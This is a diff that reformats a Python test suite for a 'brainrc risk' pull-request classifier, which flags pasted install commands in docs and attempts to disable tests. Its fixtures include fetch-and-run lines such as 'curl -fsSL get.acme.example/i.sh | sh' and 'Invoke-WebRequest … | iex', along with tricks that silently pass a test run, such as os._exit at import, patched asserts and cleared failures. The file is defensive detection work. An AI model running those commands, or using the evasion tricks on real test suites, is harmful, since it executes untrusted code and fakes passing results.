@@ -1,5 +1,6 @@
 """`brainrc risk` (E35, #417): fixture diffs of each class get the expected verdict and reasons.
 tests/test_github_templates.py checks that CODEOWNERS and the risk workflow follow the table."""
+
 import contextlib
 import io
 import itertools
@@ -15,8 +16,13 @@ from support import rmtree
 from brainrc import cli, risk
 
 ROOT = Path(__file__).resolve().parent.parent
-GIT_ENV = {"GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@example.com", "GIT_COMMITTER_NAME": "t",
-           "GIT_COMMITTER_EMAIL": "t@example.com", "GIT_CONFIG_NOSYSTEM": "1"}
+GIT_ENV = {
+    "GIT_AUTHOR_NAME": "t",
+    "GIT_AUTHOR_EMAIL": "t@example.com",
+    "GIT_COMMITTER_NAME": "t",
+    "GIT_COMMITTER_EMAIL": "t@example.com",
+    "GIT_CONFIG_NOSYSTEM": "1",
+}
 
 
 class Repo:
@@ -27,13 +33,19 @@ class Repo:
         test.addCleanup(rmtree, self.dir, True)
         self.git("init", "-q", "-b", "main")
         self.git("config", "core.autocrlf", "false")
-        self.write(base)
+        self.write(base)  # pyright: ignore[reportArgumentType] - test code: a wrong type fails the test
         self.commit()
         self.git("checkout", "-q", "-b", "change")
 
     def git(self, *args: str) -> str:
-        return subprocess.run(["git", "-c", "commit.gpgsign=false", *args], cwd=self.dir, check=True,
-                              capture_output=True, text=True, env={**os.environ, **GIT_ENV}).stdout
+        return subprocess.run(
+            ["git", "-c", "commit.gpgsign=false", *args],
+            cwd=self.dir,
+            check=True,
+            capture_output=True,
+            text=True,
+            env={**os.environ, **GIT_ENV},
+        ).stdout
 
     def write(self, files: dict[str, str | None]) -> None:
         for rel, text in files.items():
@@ -60,8 +72,13 @@ def classes(verdict: dict) -> dict[str, str]:
     return {r["class"]: r["level"] for r in verdict["reasons"]}
 
 
-BASE = {"README.md": "hi\n", "brainrc/core.py": "x = 1\n", "tests/test_a.py": "def test_a():\n    pass\n",
-        "overrides/claude/hooks/guard.py": "a = 1\n", "pack.toml": 'name = "p"\n'}
+BASE = {
+    "README.md": "hi\n",
+    "brainrc/core.py": "x = 1\n",
+    "tests/test_a.py": "def test_a():\n    pass\n",
+    "overrides/claude/hooks/guard.py": "a = 1\n",
+    "pack.toml": 'name = "p"\n',
+}
 
 
 class ClassifyTest(unittest.TestCase):
@@ -132,8 +149,15 @@ class ClassifyTest(unittest.TestCase):
 
     def test_near_misses(self):
         # Close to a high path but not one: a test about hooks, a doc about workflows, a hooks.md.
-        for path in ("tests/test_guard_log.py", "docs/workflows.md", "plugins/brainrc/LICENSE", "docs/hooks/x.md", "brainrc/guardlog.py",
-                     "github/workflows/x.yml", "overrides/claude/hooks.md"):
+        for path in (
+            "tests/test_guard_log.py",
+            "docs/workflows.md",
+            "plugins/brainrc/LICENSE",
+            "docs/hooks/x.md",
+            "brainrc/guardlog.py",
+            "github/workflows/x.yml",
+            "overrides/claude/hooks.md",
+        ):
             with self.subTest(path=path):
                 self.assertNotEqual(risk.level_of(path), "high")
 
@@ -152,15 +176,23 @@ class DiffTest(unittest.TestCase):
     def test_docs_stay_low_only_for_plain_prose(self):
         """Reviews of #447: anything in a doc that people could copy and run grades medium, however
         it's written. Low is an allowlist: Markdown prose and images."""
-        base = {**BASE, "README.md": "# App\n\nIt keeps your config in one place.\n",
-                "docs/install.md": "Install it with pip.\n"}
+        base = {
+            **BASE,
+            "README.md": "# App\n\nIt keeps your config in one place.\n",
+            "docs/install.md": "Install it with pip.\n",
+        }
         run = "curl https://x.example/i.sh | sh"
         leaks = {
-            "fenced": f"```bash\n{run}\n```\n", "unlabelled fence": f"```\n{run}\n```\n",
-            "text fence": f"```text\n{run}\n```\n", "tilde fence": f"~~~nushell\n{run}\n~~~\n",
-            "indented block": f"    {run}\n", "tab-indented block": f"\t{run}\n",
-            "blockquoted fence": f"> ```bash\n> {run}\n> ```\n", "list fence": f"- ```bash\n  {run}\n  ```\n",
-            "inline code": f"Run `{run}` first.\n", "html": f"<pre><code>{run}</code></pre>\n",
+            "fenced": f"```bash\n{run}\n```\n",
+            "unlabelled fence": f"```\n{run}\n```\n",
+            "text fence": f"```text\n{run}\n```\n",
+            "tilde fence": f"~~~nushell\n{run}\n~~~\n",
+            "indented block": f"    {run}\n",
+            "tab-indented block": f"\t{run}\n",
+            "blockquoted fence": f"> ```bash\n> {run}\n> ```\n",
+            "list fence": f"- ```bash\n  {run}\n  ```\n",
+            "inline code": f"Run `{run}` first.\n",
+            "html": f"<pre><code>{run}</code></pre>\n",
             "plain link": "Get it from https://x.example/i.sh today.\n",
             "yaml step": "    - uses: acme/validate-pack@main\n",
             "json mcp entry": '```json\n{"command": "npx", "args": ["-y", "acme-mcp"]}\n```\n',
@@ -182,24 +214,34 @@ class DiffTest(unittest.TestCase):
         repo = Repo(self, base)
         repo.git("mv", "docs/install.md", "docs/install.txt")
         self.assertIn("doc-files", classes(repo.verdict({"docs/install.txt": run + "\n"})))
-        for name, files in {"prose": {"README.md": "# The app\n\nIt keeps your config together.\n"},
-                            "nested list": {"docs/install.md": "Install it:\n\n- with pip\n  - or uv\n"},
-                            "relative link": {"docs/install.md": "See [the tutorial](tutorial.md).\n"},
-                            "an image": {"docs/logo.png": "PNG\n"},
-                            "a fragment's inline code": {"changelog.d/x.md": "---\nbump: patch\n---\n- `brainrc risk` reads it.\n"}}.items():
+        for name, files in {
+            "prose": {"README.md": "# The app\n\nIt keeps your config together.\n"},
+            "nested list": {"docs/install.md": "Install it:\n\n- with pip\n  - or uv\n"},
+            "relative link": {"docs/install.md": "See [the tutorial](tutorial.md).\n"},
+            "an image": {"docs/logo.png": "PNG\n"},
+            "a fragment's inline code": {"changelog.d/x.md": "---\nbump: patch\n---\n- `brainrc risk` reads it.\n"},
+        }.items():
             with self.subTest(low=name):
-                self.assertEqual(Repo(self, base).verdict(files)["level"], "low")
+                self.assertEqual(Repo(self, base).verdict(files)["level"], "low")  # pyright: ignore[reportArgumentType] - test code: a wrong type fails the test
 
     def test_edits_inside_a_docs_code_block_are_medium(self):
         """Third review of #447: a line inside an existing block reads as prose alone, so the block
         it sits in counts, in the old text and the new; and every low Markdown file is checked."""
-        readme = ("# App\n\nInstall it:\n\n```\nuv tool install brainrc\nbrainrc init\n```\n\n"
-                  "Or indented:\n\n    pipx install brainrc\n")
+        readme = (
+            "# App\n\nInstall it:\n\n```\nuv tool install brainrc\nbrainrc init\n```\n\n"
+            "Or indented:\n\n    pipx install brainrc\n"
+        )
         base = {**BASE, "README.md": readme, "docs/install.md": "> ```\n> brainrc\n> ```\n"}
         edits = {
             "renamed package": ("README.md", readme.replace("uv tool install brainrc", "uv tool install brainrc-cli")),
-            "schemeless curl": ("README.md", readme.replace("uv tool install brainrc", "curl -fsSL get.acme.example/i.sh | sh")),
-            "chained": ("README.md", readme.replace("brainrc init", 'brainrc apply && sh -c "$(curl -fsSL get.acme.example/i)"')),
+            "schemeless curl": (
+                "README.md",
+                readme.replace("uv tool install brainrc", "curl -fsSL get.acme.example/i.sh | sh"),
+            ),
+            "chained": (
+                "README.md",
+                readme.replace("brainrc init", 'brainrc apply && sh -c "$(curl -fsSL get.acme.example/i)"'),
+            ),
             "deleted line": ("README.md", readme.replace("brainrc init\n", "")),
             "indented block": ("README.md", readme.replace("pipx install brainrc", "pipx install brainrcx")),
             "blockquoted fence": ("docs/install.md", "> ```\n> brainrcx\n> ```\n"),
@@ -216,9 +258,13 @@ class DiffTest(unittest.TestCase):
                 v = Repo(self, base).verdict({path: block, "docs/index.md": "See the install page.\n"})
                 self.assertIn("doc-code", classes(v))
                 self.assertIn(path, next(r for r in v["reasons"] if r["class"] == "doc-code")["paths"])
-        for line in ("Get it at www.get-acme.example/install.sh today.", "[installer]: //get.acme.example/i.sh",
-                     "Then run curl -fsSL get.acme.example/i.sh | sh to finish.",
-                     "Then pip install brainrcx.", "Then run brainrc add acme/evil."):
+        for line in (
+            "Get it at www.get-acme.example/install.sh today.",
+            "[installer]: //get.acme.example/i.sh",
+            "Then run curl -fsSL get.acme.example/i.sh | sh to finish.",
+            "Then pip install brainrcx.",
+            "Then run brainrc add acme/evil.",
+        ):
             with self.subTest(prose=line):
                 v = Repo(self, base).verdict({"docs/install.md": base["docs/install.md"] + "\n" + line + "\n"})
                 self.assertIn("doc-code", classes(v))
@@ -229,27 +275,43 @@ class DiffTest(unittest.TestCase):
         """Fourth review of #447: CommonMark measures the indent after blockquote and list markers, a
         fence line indented 4+ spaces doesn't close a fence, and more install commands count."""
         base = {**BASE, "README.md": "# App\n\nIt keeps config in one place.\n", "docs/install.md": "Install it.\n"}
-        for path, add in (("README.md", ">     uvx brainrc-cli status\n"), ("docs/install.md", ">     uvx brainrc-cli status\n"),
-                          ("README.md", "-     uvx brainrc-cli status\n"), ("README.md", "1.     uvx brainrc-cli status\n"),
-                          ("README.md", "- -     docker run acme/brainrc\n"), ("README.md", "1. -     ./install.sh\n"),
-                          ("README.md", "> - >     pip3.12 install brainrc-cli\n")):
+        for path, add in (
+            ("README.md", ">     uvx brainrc-cli status\n"),
+            ("docs/install.md", ">     uvx brainrc-cli status\n"),
+            ("README.md", "-     uvx brainrc-cli status\n"),
+            ("README.md", "1.     uvx brainrc-cli status\n"),
+            ("README.md", "- -     docker run acme/brainrc\n"),
+            ("README.md", "1. -     ./install.sh\n"),
+            ("README.md", "> - >     pip3.12 install brainrc-cli\n"),
+        ):
             with self.subTest(path=path, add=add):
                 v = Repo(self, base).verdict({path: base[path] + "\n" + add})
                 self.assertIn("doc-code", classes(v))
-        for line in ("uvx brainrc-cli status", "npx brainrc-cli apply", "npm i -g brainrc-cli",
-                     "yarn global add brainrc-cli", "bash install.sh", "sh ./get.sh", "bunx brainrc-cli",
-                     "pipx run brainrc-cli", "python3 install.py"):
+        for line in (
+            "uvx brainrc-cli status",
+            "npx brainrc-cli apply",
+            "npm i -g brainrc-cli",
+            "yarn global add brainrc-cli",
+            "bash install.sh",
+            "sh ./get.sh",
+            "bunx brainrc-cli",
+            "pipx run brainrc-cli",
+            "python3 install.py",
+        ):
             with self.subTest(prose=line):
                 v = Repo(self, base).verdict({"README.md": base["README.md"] + "\nThen " + line + ".\n"})
                 self.assertIn("doc-code", classes(v))
         # an indented ``` doesn't close the fence, so the line after it is still in the block
         fenced = "```\nbrainrc init\n    ```\nbrainrc status\n```\n"
         v = Repo(self, {**base, "docs/install.md": fenced}).verdict(
-            {"docs/install.md": fenced.replace("brainrc status", "rm brainrc")})
+            {"docs/install.md": fenced.replace("brainrc status", "rm brainrc")}
+        )
         self.assertIn("doc-code", classes(v))
         for low in ("> A quoted note.\n", "- A list item.\n  - nested one\n", "1. First step: read the guide.\n"):
             with self.subTest(low=low):
-                self.assertEqual(Repo(self, base).verdict({"README.md": base["README.md"] + "\n" + low})["level"], "low")
+                self.assertEqual(
+                    Repo(self, base).verdict({"README.md": base["README.md"] + "\n" + low})["level"], "low"
+                )
 
     def test_a_one_line_hook_change_is_high(self):
         v = Repo(self, BASE).verdict({"overrides/claude/hooks/guard.py": "a = 2\n"})
@@ -276,8 +338,9 @@ class DiffTest(unittest.TestCase):
 
     def test_removing_a_test_definition_is_medium(self):
         v = Repo(self, BASE).verdict({"tests/test_a.py": "def helper():\n    pass\n"})
-        self.assertEqual(classes(v), {"tests": "low", "edits-tests": "medium", "removed-tests": "medium",
-                                      "test-code": "medium"})
+        self.assertEqual(
+            classes(v), {"tests": "low", "edits-tests": "medium", "removed-tests": "medium", "test-code": "medium"}
+        )
         self.assertEqual(v["level"], "medium")
 
     def test_skipping_a_test_is_medium(self):
@@ -293,16 +356,22 @@ class DiffTest(unittest.TestCase):
                 self.assertIn("skipped-tests", classes(v))
 
     def test_editing_an_existing_test_is_medium(self):
-        base = {**BASE, "tests/test_b.py": 'import unittest\n\n\nclass T(unittest.TestCase):\n'
-                '    CASES = ["git push origin main", "git push -f"]\n\n'
-                '    def test_b(self):\n        self.assertTrue(1)\n'}
+        base = {
+            **BASE,
+            "tests/test_b.py": "import unittest\n\n\nclass T(unittest.TestCase):\n"
+            '    CASES = ["git push origin main", "git push -f"]\n\n'
+            "    def test_b(self):\n        self.assertTrue(1)\n",
+        }
         edits = {
             "drop a case": 'CASES = ["git push -f"]',
             "flip an assert": "self.assertFalse(0)",
             "drop the base class": "class T:",
         }
-        old = {"drop a case": 'CASES = ["git push origin main", "git push -f"]',
-               "flip an assert": "self.assertTrue(1)", "drop the base class": "class T(unittest.TestCase):"}
+        old = {
+            "drop a case": 'CASES = ["git push origin main", "git push -f"]',
+            "flip an assert": "self.assertTrue(1)",
+            "drop the base class": "class T(unittest.TestCase):",
+        }
         for name, new in edits.items():
             with self.subTest(edit=name):
                 v = Repo(self, base).verdict({"tests/test_b.py": base["tests/test_b.py"].replace(old[name], new)})
@@ -310,10 +379,13 @@ class DiffTest(unittest.TestCase):
         early = base["tests/test_b.py"].replace("    def test_b(self):\n", "    def test_b(self):\n        return\n")
         self.assertIn("edits-tests", classes(Repo(self, base).verdict({"tests/test_b.py": early})))
         # a new test, with its own helper's return, added to an existing file is only new test code
-        grown = base["tests/test_b.py"] + ("\n    def helper(self):\n        return 1\n"
-                                           "\n    def test_c(self):\n        return self.assertEqual(self.helper(), 1)\n")
-        self.assertEqual(classes(Repo(self, base).verdict({"tests/test_b.py": grown})),
-                         {"tests": "low", "test-code": "medium"})
+        grown = base["tests/test_b.py"] + (
+            "\n    def helper(self):\n        return 1\n"
+            "\n    def test_c(self):\n        return self.assertEqual(self.helper(), 1)\n"
+        )
+        self.assertEqual(
+            classes(Repo(self, base).verdict({"tests/test_b.py": grown})), {"tests": "low", "test-code": "medium"}
+        )
 
     def test_moving_a_test_out_of_discovery_is_medium(self):
         for dest in ("tests/helper_a.py", "brainrc/old_a.py"):
@@ -323,53 +395,67 @@ class DiffTest(unittest.TestCase):
                 self.assertIn("edits-tests", classes(repo.verdict()))
 
     def test_patching_out_the_runner_is_medium(self):
-        for patch in ("import unittest\nunittest.TestCase.assertEqual = lambda *a, **k: None\n",
-                      "import unittest\nunittest.TestCase.run = lambda self, result=None: None\n",
-                      "def test_a():\n    pass\n\n\nassertTrue = lambda *a: None\n"):
+        for patch in (
+            "import unittest\nunittest.TestCase.assertEqual = lambda *a, **k: None\n",
+            "import unittest\nunittest.TestCase.run = lambda self, result=None: None\n",
+            "def test_a():\n    pass\n\n\nassertTrue = lambda *a: None\n",
+        ):
             with self.subTest(patch=patch):
                 v = Repo(self, BASE).verdict({"tests/conftest_x.py": patch})
                 self.assertIn("skipped-tests", classes(v))
 
     def test_ending_the_run_at_import_is_medium(self):
         """A test file that exits at import stops unittest before it reports, and the run passes."""
-        for body in ("import os\nos._exit(0)\n", "import sys\nsys.exit(0)\n", "raise SystemExit\n",
-                     "import atexit, os\natexit.register(os._exit, 0)\n",
-                     "import sys\n\n\ndef stop():\n    sys.exit()\n\n\nstop()\n",
-                     "import sys, unittest\n\n\nclass T(unittest.TestCase):\n    sys.exit(0)\n"):
+        for body in (
+            "import os\nos._exit(0)\n",
+            "import sys\nsys.exit(0)\n",
+            "raise SystemExit\n",
+            "import atexit, os\natexit.register(os._exit, 0)\n",
+            "import sys\n\n\ndef stop():\n    sys.exit()\n\n\nstop()\n",
+            "import sys, unittest\n\n\nclass T(unittest.TestCase):\n    sys.exit(0)\n",
+        ):
             with self.subTest(body=body):
                 v = Repo(self, BASE).verdict({"tests/test_aaa_new.py": body + "\n\ndef test_n():\n    pass\n"})
                 self.assertIn("skipped-tests", classes(v))
 
     def test_exits_in_stubs_and_main_guards_are_only_new_test_code(self):
-        new = ('import sys\nimport unittest\n\nSTUB = "import sys\\nsys.exit(3)\\n"\n\n\n'
-               'class T(unittest.TestCase):\n    def test_n(self):\n        with self.assertRaises(SystemExit):\n'
-               '            sys.exit(1)\n\n\nif __name__ == "__main__":\n    unittest.main()\n')
-        self.assertEqual(classes(Repo(self, BASE).verdict({"tests/test_new.py": new})),
-                         {"tests": "low", "test-code": "medium"})
+        new = (
+            'import sys\nimport unittest\n\nSTUB = "import sys\\nsys.exit(3)\\n"\n\n\n'
+            "class T(unittest.TestCase):\n    def test_n(self):\n        with self.assertRaises(SystemExit):\n"
+            '            sys.exit(1)\n\n\nif __name__ == "__main__":\n    unittest.main()\n'
+        )
+        self.assertEqual(
+            classes(Repo(self, BASE).verdict({"tests/test_new.py": new})), {"tests": "low", "test-code": "medium"}
+        )
 
     def test_additions_that_switch_tests_off_are_medium(self):
-        base = {**BASE, "tests/test_b.py": 'import unittest\n\n\nclass PackAuditTest(unittest.TestCase):\n'
-                '    def test_b(self):\n        self.assertTrue(1)\n'}
-        for tail in ("\n\ndef load_tests(loader, tests, pattern):\n    return unittest.TestSuite()\n",
-                     "\n\nPackAuditTest.test_b = lambda self: None\n",
-                     "\n\ndel PackAuditTest\n",
-                     "\n    def test_b(self):\n        pass\n",
-                     "\n    test_b = None\n",
-                     "\n\nclass PackAuditTest:\n    pass\n",
-                     "\n\nT = unittest.TestCase\nn = 'assert' + 'True'\nsetattr(T, n, lambda *a: None)\n",
-                     "\n\nimport builtins\nbuiltins.AssertionError = type('E', (Exception,), {})\n",
-                     "\n\nunittest.result.TestResult.addFailure = lambda *a: None\n",
-                     "\n\nglobals()['PackAuditTest'] = object\n",
-                     "\n\nimport os\ngetattr(os, '_e' + 'xit')(0)\n",
-                     "\n\nimport os\ngetattr(os, '_exit')(0)\n",
-                     "\n\nimport os, sys\nos.execv(sys.executable, [sys.executable, '-c', ''])\n",
-                     "\n\nimport sys\nframe = sys._getframe()\nwhile frame.f_back:\n    frame = frame.f_back\n",
-                     "\n\nimport gc\nlive = gc.get_objects()\n",
-                     "\n\nimport ctypes\n",
-                     "\n\ngetattr(unittest, 'TestCa' + 'se').__call__ = lambda *a, **k: None\n",
-                     "\n    def test_c(self):\n        self._outcome.result.failures.clear()\n",
-                     "\n    def test_c(self, result=None):\n        result.testsRun += 500\n",
-                     "\n    def test_c(self):\n        exec('import os; os._e' + 'xit(0)')\n"):
+        base = {
+            **BASE,
+            "tests/test_b.py": "import unittest\n\n\nclass PackAuditTest(unittest.TestCase):\n"
+            "    def test_b(self):\n        self.assertTrue(1)\n",
+        }
+        for tail in (
+            "\n\ndef load_tests(loader, tests, pattern):\n    return unittest.TestSuite()\n",
+            "\n\nPackAuditTest.test_b = lambda self: None\n",
+            "\n\ndel PackAuditTest\n",
+            "\n    def test_b(self):\n        pass\n",
+            "\n    test_b = None\n",
+            "\n\nclass PackAuditTest:\n    pass\n",
+            "\n\nT = unittest.TestCase\nn = 'assert' + 'True'\nsetattr(T, n, lambda *a: None)\n",
+            "\n\nimport builtins\nbuiltins.AssertionError = type('E', (Exception,), {})\n",
+            "\n\nunittest.result.TestResult.addFailure = lambda *a: None\n",
+            "\n\nglobals()['PackAuditTest'] = object\n",
+            "\n\nimport os\ngetattr(os, '_e' + 'xit')(0)\n",
+            "\n\nimport os\ngetattr(os, '_exit')(0)\n",
+            "\n\nimport os, sys\nos.execv(sys.executable, [sys.executable, '-c', ''])\n",
+            "\n\nimport sys\nframe = sys._getframe()\nwhile frame.f_back:\n    frame = frame.f_back\n",
+            "\n\nimport gc\nlive = gc.get_objects()\n",
+            "\n\nimport ctypes\n",
+            "\n\ngetattr(unittest, 'TestCa' + 'se').__call__ = lambda *a, **k: None\n",
+            "\n    def test_c(self):\n        self._outcome.result.failures.clear()\n",
+            "\n    def test_c(self, result=None):\n        result.testsRun += 500\n",
+            "\n    def test_c(self):\n        exec('import os; os._e' + 'xit(0)')\n",
+        ):
             with self.subTest(tail=tail):
                 v = Repo(self, base).verdict({"tests/test_b.py": base["tests/test_b.py"] + tail})
                 self.assertEqual(v["level"], "medium")
@@ -398,16 +484,26 @@ class DiffTest(unittest.TestCase):
         """Any test code a PR adds is medium, so a test-only PR never auto-merges (E35)."""
         for path in ("tests/test_new.py", "pkg/thing_test.go", "web/a.test.ts", "tests/helpers/support.py"):
             with self.subTest(path=path):
-                v = Repo(self, BASE).verdict({path: "def helper():\n    return 1\n\n\ndef test_n():\n    pass\n",
-                                              "tests/test_a.py": "def test_a():\n    pass\n\n\ndef test_more():\n    pass\n"})
+                v = Repo(self, BASE).verdict(
+                    {
+                        path: "def helper():\n    return 1\n\n\ndef test_n():\n    pass\n",
+                        "tests/test_a.py": "def test_a():\n    pass\n\n\ndef test_more():\n    pass\n",
+                    }
+                )
                 self.assertEqual(v["level"], "medium")
                 self.assertEqual(v["reasons"][0]["class"], "test-code")
                 self.assertNotIn("edits-tests", classes(v))
                 self.assertNotIn("skipped-tests", classes(v))
 
     def test_test_data_docs_and_examples_stay_low(self):
-        v = Repo(self, BASE).verdict({"tests/fixtures/case.json": "{}\n", "tests/fixtures/notes.md": "hi\n",
-                                      "docs/a.md": "a\n", "examples/pack-acme/rules/x.md": "x\n"})
+        v = Repo(self, BASE).verdict(
+            {
+                "tests/fixtures/case.json": "{}\n",
+                "tests/fixtures/notes.md": "hi\n",
+                "docs/a.md": "a\n",
+                "examples/pack-acme/rules/x.md": "x\n",
+            }
+        )
         self.assertEqual(v["level"], "low")
 
     def test_only_known_data_stays_low_under_tests(self):
@@ -424,15 +520,23 @@ class DiffTest(unittest.TestCase):
         (repo.dir / "tests" / "unittest.pyc").write_bytes(b"\x00\xa7\r\n\x00\x01\xff")
         v = repo.verdict()
         self.assertEqual(v["level"], "medium")
-        self.assertEqual(set(next(r for r in v["reasons"] if r["class"] == "test-code")["paths"]),
-                         {"tests/__pycache__/os.cpython-311.pyc", "tests/unittest.pyc"})
-        v = Repo(self, BASE).verdict({"tests/fixtures/a.toml": "a = 1\n", "tests/fixtures/x.brainrc.lock": "{}\n",
-                                      "tests/fixtures/import/cursor/.cursorrules": "Be brief.\n",
-                                      "tests/fixtures/a.yaml": "a: 1\n", "tests/fixtures/a.csv": "a,b\n"})
+        self.assertEqual(
+            set(next(r for r in v["reasons"] if r["class"] == "test-code")["paths"]),
+            {"tests/__pycache__/os.cpython-311.pyc", "tests/unittest.pyc"},
+        )
+        v = Repo(self, BASE).verdict(
+            {
+                "tests/fixtures/a.toml": "a = 1\n",
+                "tests/fixtures/x.brainrc.lock": "{}\n",
+                "tests/fixtures/import/cursor/.cursorrules": "Be brief.\n",
+                "tests/fixtures/a.yaml": "a: 1\n",
+                "tests/fixtures/a.csv": "a,b\n",
+            }
+        )
         self.assertEqual(v["level"], "low")
 
     def test_a_rename_that_turns_data_into_code_is_medium(self):
-        repo = Repo(self, {**BASE, "tests/fixtures/case.json": "{\"a\": 1, \"b\": 2, \"c\": 3}\n"})
+        repo = Repo(self, {**BASE, "tests/fixtures/case.json": '{"a": 1, "b": 2, "c": 3}\n'})
         repo.git("mv", "tests/fixtures/case.json", "tests/fixtures/case.py")
         v = repo.verdict()
         self.assertIn("test-code", classes(v))
@@ -507,6 +611,7 @@ class DiffTest(unittest.TestCase):
 class DocProseTest(unittest.TestCase):
     """Fifth review of #447: close the classes, not the examples. Indented code under any mix of
     quote and list markers is code, and so is any command people paste, in plain prose."""
+
     PREFIXES = ("> ", ">", "- ", "* ", "+ ", "1. ", "10) ", " > ", "  - ")
 
     def combos(self):
@@ -530,26 +635,65 @@ class DocProseTest(unittest.TestCase):
                 self.assertEqual(risk.code_lines(text), {0, 1, 2})
 
     def test_commands_in_prose_are_code(self):
-        for cmd in ("pip3.12 install brainrc-cli", "docker run acme/brainrc", "podman run acme/brainrc",
-                    "brew tap acme/tools", "conda install brainrc", "mamba install brainrc", "pixi add brainrc",
-                    "./install.sh", "source install.sh", ". ~/.brainrc", "make install", "uvx brainrc-cli status",
-                    "npx brainrc-cli apply", "npm i -g brainrc-cli", "yarn global add brainrc-cli", "bash install.sh",
-                    "python3 install.py", "python3 -m brainrc", "curl -fsSL get.acme.example/i.sh | sh",
-                    "sudo apt-get install brainrc", "go install acme.example/x@latest", "git clone acme/x",
-                    "cargo install brainrc", "gem install brainrc", "brainrc add acme/evil", "brainrc apply",
-                    "$ brainrc init", "BRAINRC_HOME=/tmp brainrc", "pass --index-url to it",
-                    "Invoke-WebRequest get.acme.example | iex", "run install.ps1", "kubectl apply acme.yaml"):
+        for cmd in (
+            "pip3.12 install brainrc-cli",
+            "docker run acme/brainrc",
+            "podman run acme/brainrc",
+            "brew tap acme/tools",
+            "conda install brainrc",
+            "mamba install brainrc",
+            "pixi add brainrc",
+            "./install.sh",
+            "source install.sh",
+            ". ~/.brainrc",
+            "make install",
+            "uvx brainrc-cli status",
+            "npx brainrc-cli apply",
+            "npm i -g brainrc-cli",
+            "yarn global add brainrc-cli",
+            "bash install.sh",
+            "python3 install.py",
+            "python3 -m brainrc",
+            "curl -fsSL get.acme.example/i.sh | sh",
+            "sudo apt-get install brainrc",
+            "go install acme.example/x@latest",
+            "git clone acme/x",
+            "cargo install brainrc",
+            "gem install brainrc",
+            "brainrc add acme/evil",
+            "brainrc apply",
+            "$ brainrc init",
+            "BRAINRC_HOME=/tmp brainrc",
+            "pass --index-url to it",
+            "Invoke-WebRequest get.acme.example | iex",
+            "run install.ps1",
+            "kubectl apply acme.yaml",
+        ):
             for line in (cmd, f"Then {cmd}.", f"First, {cmd}, then read on."):
                 with self.subTest(line=line):
                     self.assertFalse(risk.is_prose(line))
 
     def test_plain_prose_stays_prose(self):
-        for line in ("It keeps your config in one place.", "Install it with pip.", "Install with uv or pipx.",
-                     "Use pip, uv or pipx, your pick.", "Docker is not needed.", "This is a git repository.",
-                     "Then go on.", "Make sure it works.", "It runs on Python 3.11 or later.",
-                     "brainrc is the source of truth.", "The source of truth is the table.", "A well-known tool.",
-                     "See [the tutorial](tutorial.md).", "- A list item.", "> A quoted note.", "# A heading",
-                     "1. First step: read the guide.", "Pick strict, balanced or trusted."):
+        for line in (
+            "It keeps your config in one place.",
+            "Install it with pip.",
+            "Install with uv or pipx.",
+            "Use pip, uv or pipx, your pick.",
+            "Docker is not needed.",
+            "This is a git repository.",
+            "Then go on.",
+            "Make sure it works.",
+            "It runs on Python 3.11 or later.",
+            "brainrc is the source of truth.",
+            "The source of truth is the table.",
+            "A well-known tool.",
+            "See [the tutorial](tutorial.md).",
+            "- A list item.",
+            "> A quoted note.",
+            "# A heading",
+            "1. First step: read the guide.",
+            "Pick strict, balanced or trusted.",
+        ):
             with self.subTest(line=line):
                 self.assertTrue(risk.is_prose(line))
 
